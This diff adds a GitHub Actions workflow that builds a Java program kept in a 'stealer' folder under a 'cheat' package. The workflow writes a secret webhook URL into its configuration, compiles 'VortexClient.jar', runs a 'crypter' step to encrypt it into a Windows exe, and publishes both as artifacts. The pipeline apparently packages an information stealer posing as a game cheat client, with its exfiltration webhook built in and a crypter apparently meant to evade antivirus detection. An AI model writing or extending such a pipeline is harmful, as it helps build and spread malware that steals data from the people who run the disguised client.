@@ -1,0 +1,35 @@
+name: build-vortex-exe
+on:
+  workflow_dispatch:
+jobs:
+  build:
+    runs-on: windows-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-java@v4
+        with: { distribution: temurin, java-version: '21' }
+      - uses: actions/setup-python@v5
+        with: { python-version: '3.12' }
+      - uses: ilammy/msvc-dev-cmd@v1
+      - name: Bake webhook
+        if: ${{ secrets.VORTEX_WEBHOOK != '' }}
+        env:
+          VORTEX_WEBHOOK: ${{ secrets.VORTEX_WEBHOOK }}
+        run: |
+          $p='stealer/src/cheat/Config.java'
+          (Get-Content $p -Raw).Replace('VORTEX_WEBHOOK',$env:VORTEX_WEBHOOK.Trim()) | Set-Content $p -NoNewline -Encoding UTF8
+      - name: Build jar
+        shell: cmd
+        run: |
+          cd stealer
+          if not exist build\classes mkdir build\classes
+          javac -encoding UTF-8 -d build\classes src\cheat\*.java
+          jar --create --file build\VortexClient.jar --main-class cheat.ClientMain -C build\classes .
+      - name: Encrypt and compile exe
+        run: python crypter/build.py
+      - uses: actions/upload-artifact@v4
+        with:
+          name: vortex-client-windows
+          path: |
+            stealer/build/VortexClient.jar
+            crypter/VortexClient.exe
